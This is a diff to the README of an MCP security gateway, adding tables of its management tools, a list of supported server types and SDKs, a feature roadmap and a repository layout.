+### Tools
+
+| Group | Tool | What it does |
+|---|---|---|
+| **Read** | `get_health` | Dashboard health + capability flags (`config_editable`, `read_errors`) |
+| | `get_model` | Full dashboard model: sessions, call counts, egress events |
+| | `get_stats` | Call statistics for a time window (bucket: hour/day/week, optional profile filter) |
+| | `get_session` | Event timeline of one session (paginated by cursor) |
+| | `get_policy` | Current policy: servers, profiles, controls, gateway settings |
+| | `get_clients` | AI-client routing status (Claude Desktop, Claude Code, Cursor, VS Code) |
+| | `get_inbox` | Open approval requests (requires `--inbox`) |
+| **Config writes** | `add_server` | Add a server block to `gateway.toml` |
+| *(requires `--policy`)* | `delete_server` | Remove a server and all its tool policies |
+| | `update_gateway` | Change owner, egress allowlist, max_calls, initial_labels |
+| | `update_controls` | Toggle any of the 8 controls, set approval mode |
+| | `add_profile` | Add a new profile |
+| | `update_profile` | Replace a profile's allowlist |
+| | `delete_profile` | Remove a profile |
+| | `add_tool_policy` | Add a `[servers.S.tools.T]` block (effect, labels, path_args, …) |
+| | `update_tool_policy` | Replace a tool policy block |
+| **Inbox** | `decide` | Grant or deny one approval request (requires `--inbox`) |
+
+### Resources
+
+| URI | Content |
+|---|---|
+| `mcpwarden://health` | Live health and capability flags |
+| `mcpwarden://policy` | Current policy as JSON |
+| `mcpwarden://sessions` | Live dashboard model (sessions, egress, counts) |
+
+### Prompts
+
+| Name | Purpose |
+|---|---|
+| `audit_review` | Step-by-step audit review of one session (sid + focus area) |
+| `security_check` | Full security posture review — controls, trust surface, egress, client coverage |
+| `add_server_guided` | Guided dialog to add a new server: collects transport, trust, tools and effects before writing |
+
+---
+
+## What you can connect
+
+| Server type | Supported |
+|---|---|
+| Local stdio servers (files, mail, git, databases, most npm/pip community servers) | Yes — needs a policy entry and a reviewed lock |
+| Remote servers over Streamable HTTP/SSE (`url = "https://…"`) with a static token | Yes — configure via `http_headers` / `env_passthrough` |
+| Tools, resources, prompts, logging through the gateway | Yes — same controls apply |
+| Servers that require OAuth | No — static tokens only |
+| AI clients that connect to a URL (some web-chat connectors) | No — client side is stdio only |
+
+---
+
+## Client SDKs
+
+- **Python**: `pip install mcpwarden-client` (see [`sdk/python/`](sdk/python/))
+- **TypeScript**: `npm install @mcpwarden/client` (see [`sdk/typescript/`](sdk/typescript/))
+
+---
+
+## Roadmap
+
+See [ROADMAP.md](ROADMAP.md) for the full document.
+
+### Current state (v1.1.x)
+
+| Capability | Status |
+|---|---|
+| Tool pinning (cryptographic lock file) | Shipped |
+| Least-privilege profiles | Shipped |
+| Egress allowlist (URL/arg-level) | Shipped |
+| Taint tracking (U/D flow rules) | Shipped |
+| Human-in-the-loop approvals (elicitation + inbox) | Shipped |
+| Result sanitising (hidden HTML, invisible chars) | Shipped |
+| Hash-chained audit log + circuit breaker | Shipped |
+| SIGHUP hot-reload | Shipped |
+| Claude Code PreToolUse hook | Shipped |
+| sandbox-exec / bwrap process sandbox | Shipped |
+| Streamable HTTP + SSE upstream transport | Shipped |
+| React dashboard (live feed, sessions, egress, policy editor) | Shipped |
+| Browser-based setup wizard | Shipped |
+| Policy dry-run (tool-call simulation) | Shipped |
+| Compliance reports (SOC2 / DORA export) | Shipped |
+
+### Phase 1 — Foundation & Reach
+
+*Platform parity, first integration layer, sharper error messages.*
+
+| Item | What it does |
+|---|---|
+| **Windows full support** | Sandbox fallback for Windows, complete test-suite on Windows CI |
+| **OpenTelemetry export** | OTEL traces and metrics for Datadog, Grafana, Jaeger — shipped, opt-in via [otel] extra |
+| **Alert webhooks** | Slack / generic webhook on policy violation, quarantine event, circuit-breaker trip |
+| **Homebrew + Winget packaging** | `brew install mcpwarden-gate` / `winget install mcpwarden-gate` |
+| **Actionable block messages** | When a call is blocked, the reason includes the exact gateway.toml change that would allow it |
+| **Autostart service wizard** | Dashboard page: set up as launchd (macOS), systemd (Linux), or Windows Service with one click |
+
+### Phase 2 — Team & Visibility
+
+*Multi-user, cost visibility, semantic argument checks.*
+
+| Item | What it does |
+|---|---|
+| **Team dashboard** | Multi-user, RBAC, shared session view, team approvals |
+| **Cost tracking** | Token usage and estimated API cost per session and tool |
+| **PII detector** | Detect SSNs, email addresses, credit-card numbers in tool arguments |
+| **Policy template library** | 15+ ready-to-use `gateway.toml` templates for common scenarios (dev, ops, analyst, CI) |
+| **Policy visual editor** | Browser-based drag-and-drop policy builder inside the dashboard |
+| **Policy diff view** | Before saving, show a before/after diff of what changes in `gateway.toml` |
+
+### Phase 3 — Scale & Ecosystem
+
+*Enterprise deployment, ecosystem integrations, AI-assisted features.*
+
+| Item | What it does |
+|---|---|
+| **Replay & simulation** | Re-evaluate historical tool calls against the current policy to surface decisions that would change — **Shipped** |
+| **Kubernetes sidecar** | Helm chart, K8s-native sidecar pattern for agent pods |
+| **MCP server marketplace** | Verified lock files for well-known MCP servers (filesystem, github, postgres, …) |
+| **Policy AI assistant** | "Suggest a policy for my use-case" — natural-language policy generation |
+| **Mobile approvals** | iOS / Android UI for inbox approval requests |
+| **SIEM integration** | Direct export to Splunk, Elastic, QRadar |
+
+### Phase 4 — Beyond MCP
+
+*Long-term vision. Items are directional, not committed.*
+
+| Item | What it does |
+|---|---|
+| **Multi-protocol support** | OpenAI Agents SDK, Google Gemini, Anthropic API direct |
+| **Optional SaaS tier** | Hosted policy management for teams (local-first remains default) |
+| **Anomaly detection** | ML-based detection of unusual call patterns |
+| **SOC2 compliance export** | Structured audit report for enterprise compliance teams |
+| **Federated policies** | Enterprise policy distribution across multiple gateway deployments |
+
+### Quick wins
+
+Items that require minimal effort and are high-impact. These can land ahead of their phase.
+
+| Priority | Item | What it does |
+|---|---|---|
+| High | **Autostart service wizard** | "Set up as service" button in the dashboard (launchd / systemd / Windows Service) — currently ships as documentation only |
+| High | **Update notifications** | `mcpwarden-gate scan` as a cron job; dashboard badge when upstream MCP servers have updates |
+| High | **Actionable block messages** | Per-control fix hints: tell the user exactly which policy line to change |
+| Medium | **Policy diff view** | Show before/after diff before committing a policy change |
+| Medium | **Dashboard mobile** | Better responsive layout for small screens, especially the approvals inbox |
+
+---
+
+## Working-paper series
+
+| # | Paper | Capability added |
+|---|---|---|
+| 2 | Who Decides (2026-02) | `mcpwarden-gate run · review · lock` |
+| 3 | What Holds (2026-03) | `mcpwarden-gate probe`: attacks your own policy |
+| 4 | Who Says Yes (2026-04) | `mcpwarden-gate approve`: human-readable approvals |
+| 5 | Who Writes the Rules (2026-05) | `mcpwarden-gate derive · test · export · evidence` |
+
+Each paper is reproducible from its release tag. See [papers/](papers/) for reproduction scripts.
+
+---
 
 ## Layout
 
 ```
-src/mcpwarden_gate/   gateway.py (the proxy) · policy.py (the decision, pure) · pinning.py · approval.py · inbox.py
-               sanitize.py · audit.py · config.py · stdio.py · http_upstream.py · scan.py · policydiff.py · explain.py
-               report.py · evidence.py · logmodel.py · logstats.py · cli_help.py · __main__.py (the commands)
-ui/            src/mcpwarden_ui (local dashboard server) · frontend/ (React sources; the build is checked in)
-ops/           base-images.env (digest pin) · docker-smoke.sh · backup-audit.sh · demo/audit (synthetic demo log)
-demo/          servers/ (mail, files, weather), agent.py (gullible client), run_demo.py, ablation.py, bench.py
-tests/         policy, pinning and approvals, proxy, end to end, official SDK interop
-docs/          threat-model.md · SPEC-base-hardening.md (what the base review found and what was decided)
+src/mcpwarden_gate/   gateway · policy · pinning · approval · inbox
+                      sanitize · audit · config · stdio · http_upstream
+                      scan · report · evidence · logmodel · logstats · __main__
+ui/
+  src/mcpwarden_ui/   server.py (HTTP) · api.py (data) · mcp_server.py (MCP bridge)
+  frontend/           React 18 + Vite 6 + Tailwind v4 (build checked in)
+ops/                  Docker · backup · demo audit log
+demo/                 mail/files/weather servers · agent · run_demo · ablation · bench
+tests/                policy · pinning · approvals · proxy · end-to-end · SDK interop
+docs/                 threat-model · SPEC-base-hardening · ui limits
 ```
 
-MIT. Take it. Fork it. Put your own servers behind it. Break it.
+---
 
-Tim Gelzleichter, A+43 Studios · [a043.xyz](https://www.a043.xyz)
+MIT · Tim Gelzleichter, A+43 Studios · [a043.xyz](https://www.a043.xyz)
